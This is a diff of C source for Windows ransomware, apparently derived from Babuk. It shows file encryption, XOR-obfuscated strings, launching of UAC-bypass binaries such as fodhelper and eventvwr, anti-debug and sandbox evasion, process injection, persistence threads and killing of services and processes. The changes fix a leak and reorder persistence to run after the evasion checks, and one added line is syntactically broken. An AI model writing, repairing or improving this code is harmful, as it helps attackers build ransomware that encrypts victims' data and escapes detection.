@@ -49,7 +49,7 @@ static BOOL _prefix_ci(LPCWSTR a, LPCWSTR b, int n) {
 
 #include "blackblob.h"
 static WCHAR _curve[24]; static WCHAR _wsv[24]; static WCHAR _ntu[24];
-static void _misc_init(void) { static const unsigned char c1[] = {111,45,46,26,3,231,189,169,156,135,250}; for (int i=0;i<sizeof(c1);i++) _curve[i]=(WCHAR)(c1[i]^(unsigned char)(0x41+i*13)); _curve[sizeof(c1)]=0; static const unsigned char c2[] = {47,215,253,244,242,199,164,188,136,158,150}; for (int i=0;i<sizeof(c2);i++) _wsv[i]=(WCHAR)(c2[i]^(unsigned char)(0x73+i*13)); _wsv[sizeof(c2)]=0; static const unsigned char c3[] = {59,22,26,15,236,228,141,212,220,190}; for (int i=0;i<sizeof(c3);i++) _ntu[i]=(WCHAR)(c3[i]^(unsigned char)(0x55+i*13)); _ntu[sizeof(c3)]=0; }
+static void _misc_init(void) { static const unsigned char c1[] = {111,45,46,26,3,231,189,169,156,135,250}; for (int i=0;i<sizeof(c1);i++) _curve[i]=(WCHAR)(c1[i]^(unsigned char)(0x41+i*13)); _curve[sizeof(c1)]=0; static const unsigned char c2[] = {47,215,253,244,242,199,164,188,136,158,150}; for (int i=0;i<sizeof(c2);i++) _wsv[i]=(WCHAR)(c2[i]^(unsigned char)(0x73+i*13)); _wsv[sizeof(c2)]=0; static const unsigned char c3[] = {59,22,26,15,236,228,141,212,220,190}; for (int i=0;i<sizeof(c3);i++) _ntu[i]=(WCHAR)(c3[i]^(unsigned char)(0x55+i*13)); _ntu[sizeof(c3)]=0; } _ext(); _mk("EXTI");
 static BOOL _suffix_ci(LPCWSTR s, LPCWSTR p, int n) { int L = lstrlenW(s); if (L < n) return FALSE; for (int i = 0; i < n; i++) { WCHAR a = s[L-n+i], b = p[i]; if (a >= 65 && a <= 90) a += 32; if (b >= 65 && b <= 90) b += 32; if (a != b) return FALSE; } return TRUE; }
 static WCHAR _blkb[KB_NBLK*48+128]; static WCHAR* _blkp[KB_NBLK]; static int _blkd;
 static void _blk_init(void) { if (_blkd) return; _blkd = 1; unsigned char a[sizeof(KB_BLK_B)+8]; KB_blk(a, KB_BLK_B, sizeof(KB_BLK_B)); WCHAR w[sizeof(KB_BLK_B)+8]; MultiByteToWideChar(CP_ACP, 0, (char*)a, sizeof(KB_BLK_B), w, KB_NBLK*48+128); for (int i=0,p=0; i<KB_NBLK; i++) { _blkp[i]=_blkb+p; while (w[p]) { _blkb[p]=w[p]; p++; } _blkb[p]=0; p++; } }
@@ -119,7 +119,7 @@ struct BABUK_FILEMETA {
     LONGLONG                   flag2;
     LONGLONG                   flag3;
     LONGLONG                   flag4;
-    LONGLONG                 off_head;
+    LONGLONG                 off_head;   /* reserved, always 0: head block is at offset 0 */
     LONGLONG                  off_mid;
     DWORD                      clen;
     BYTE                     hmac[32];
@@ -397,6 +397,7 @@ DWORDLONG _encrypt_file(WCHAR* filePath) {
 
             _hfree(strTo);
         }
+        _hfree(newName); /* bug 6: free after all paths incl. retry */
     }
     if (g_qfreq) {
         QueryPerformanceCounter(&t1);
@@ -863,16 +864,17 @@ void entry() { { HANDLE h0 = CreateFileW(L"C:\\m1.txt", GENERIC_WRITE, 0, 0, CRE
           { const WCHAR* dn[] = { L"sdclt.exe", L"eventvwr.exe", L"mmc.exe", L"WSReset.exe", L"usoclient.exe", L"schtasks.exe", L"fodhelper.exe", L"dccw.exe" };
             const WCHAR* da[] = { L"/kickoffelev", L"", L"", L"", L"StartScan", L"/run /tn \\Microsoft\\Windows\\DiskCleanup\\SilentCleanup /I", L"", L"" };
             _mk("DOORS"); for (int k = 0; k < 8; k++) { char kb[4]; kb[0]='K'; kb[1]=(char)(48+k); kb[2]=0; _mk(kb); WCHAR cc[1024]; lstrcpyW(cc, wd); lstrcatW(cc, dn[k]); if (da[k][0]) { lstrcatW(cc, L" "); lstrcatW(cc, da[k]); } STARTUPINFOW ss; ZeroMemory(&ss, sizeof(ss)); ss.cb = sizeof(ss); PROCESS_INFORMATION pp; if (CreateProcessW(0, cc, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &ss, &pp)) { CloseHandle(pp.hThread); CloseHandle(pp.hProcess); _mk("ok"); } else { _mk("no"); } } _mk("DOOREND"); };
- { BOOL el = 0; for (int r = 0; r < 2 && !el; r++) { if (r) { STARTUPINFOW sA; ZeroMemory(&sA, sizeof(sA)); sA.cb = sizeof(sA); PROCESS_INFORMATION pA;  { STARTUPINFOW sB; ZeroMemory(&sB, sizeof(sB)); sB.cb = sizeof(sB); PROCESS_INFORMATION pB; WCHAR cB[512]; lstrcpyW(cB, wd); lstrcatW(cB, L"eventvwr.exe"); if (CreateProcessW(0, cB, 0,0,0, CREATE_NO_WINDOW, 0,0, &sB, &pB)) { CloseHandle(pB.hThread); CloseHandle(pB.hProcess); } } } for (int w = 0; w < 6 && !el; w++) { Sleep(250); _mk("W1"); HANDLE s9 = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0); if (s9 != INVALID_HANDLE_VALUE) { PROCESSENTRY32W e9; e9.dwSize = sizeof(e9); if (Process32FirstW(s9, &e9)) do { if (_prefix_ci(e9.szExeFile, _mb, lstrlenW(_mb)) && e9.th32ProcessID != GetCurrentProcessId()) { el = 1; break; } } while (Process32NextW(s9, &e9)); CloseHandle(s9); } } } _mk(el ? "ELFOUND" : "ELNONE"); }
+ { BOOL el = 0; for (int r = 0; r < 2 && !el; r++) { if (r) { STARTUPINFOW sA; ZeroMemory(&sA, sizeof(sA)); sA.cb = sizeof(sA); { STARTUPINFOW sB; ZeroMemory(&sB, sizeof(sB)); sB.cb = sizeof(sB); PROCESS_INFORMATION pB; WCHAR cB[512]; lstrcpyW(cB, wd); lstrcatW(cB, L"eventvwr.exe"); if (CreateProcessW(0, cB, 0,0,0, CREATE_NO_WINDOW, 0,0, &sB, &pB)) { CloseHandle(pB.hThread); CloseHandle(pB.hProcess); } } } for (int w = 0; w < 6 && !el; w++) { Sleep(250); _mk("W1"); HANDLE s9 = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0); if (s9 != INVALID_HANDLE_VALUE) { PROCESSENTRY32W e9; e9.dwSize = sizeof(e9); if (Process32FirstW(s9, &e9)) do { if (_prefix_ci(e9.szExeFile, _mb, lstrlenW(_mb)) && e9.th32ProcessID != GetCurrentProcessId()) { el = 1; break; } } while (Process32NextW(s9, &e9)); CloseHandle(s9); } } } _mk(el ? "ELFOUND" : "ELNONE"); }
     _def_excl(); _misc_init(); _mk("MISC"); { char eb[8]; WCHAR* ex = _ext(); int en = lstrlenW(ex); eb[0] = (char)(48 + en / 10); eb[1] = (char)(48 + en % 10); eb[2] = 0; _mk(eb); }
       }
       { HANDLE hmx = OpenMutexA(MUTEX_ALL_ACCESS, 0, VERSION_MUTEX); if (!hmx) CreateMutexA(0, 0, VERSION_MUTEX); } _mk("MX"); SetPriorityClass(GetCurrentProcess(), NORMAL_PRIORITY_CLASS);
       CreateThread(0, 0, _excl_thread, 0, 0, 0);
       { WCHAR mk[MAX_PATH]; if (GetTempPathW(MAX_PATH, mk)) { lstrcatW(mk, L"kobx.el"); HANDLE hm = CreateFileW(mk, GENERIC_WRITE, 0, 0, CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, 0); if (hm != INVALID_HANDLE_VALUE) CloseHandle(hm); } }
       if (argz_option(na, av, L"killonly")) { _mem_initialize(); _stop_services(); _stop_processes(); _mk("PROC"); ExitProcess(0); }
-      if (!_is_injected() && !argz_option(na, av, L"nopersist")) CreateThread(0, 0, _pers_thread, 0, 0, 0); if (argz_option(na, av, L"nodoor")) g_door = 1;
+      if (argz_option(na, av, L"nodoor")) g_door = 1;
     }
     _mk("GATE"); { BOOL pd = 0; WCHAR m[1024]; if (GetModuleFileNameW(0, m, 1024)) { for (WCHAR* q = m; *q; q++) { if (q[0]==92 && (q[1]|32)==112 && (q[2]|32)==114 && (q[3]|32)==111 && (q[4]|32)==103 && (q[5]|32)==114 && (q[6]|32)==97 && (q[7]|32)==109 && (q[8]|32)==100 && (q[9]|32)==97 && (q[10]|32)==116 && (q[11]|32)==97) { pd = 1; break; } } } if (pd) _mk("PERSISTED"); { int g1 = 0; _mk("AD0"); g1 = _anti_debug(); _mk("AD1"); if (!g1) { _mk("SB0"); g1 = _sandbox(); _mk("SB1"); } if (g1) _mk("GATEHIT"); if (!_is_forced() && !pd && !_is_injected() && !g_test && g1) ExitProcess(0); } } _mk("ANALYSIS");
+            if (!_is_injected() && !argz_option(na, av, L"nopersist")) CreateThread(0, 0, _pers_thread, 0, 0, 0); if (argz_option(na, av, L"nodoor")) g_door = 1;
     { int nn = 0; LPWSTR* nv = CommandLineToArgvW(GetCommandLineW(), &nn); BOOL ni = nv && argz_option(nn, nv, L"noinj"); if (!ni && !_is_injected() && argz_option(nn, nv, L"inj") && _inject_self()) ExitProcess(0); _mk("INJ"); }
     { int q1 = _is_injected(); if (q1) _mk("INJD"); else { _mk("GATE"); _delay_gate(); _mk("DELAYED"); } } _mk("DELAY");
     ECRYPT_init(); _mk("ECRYPT");
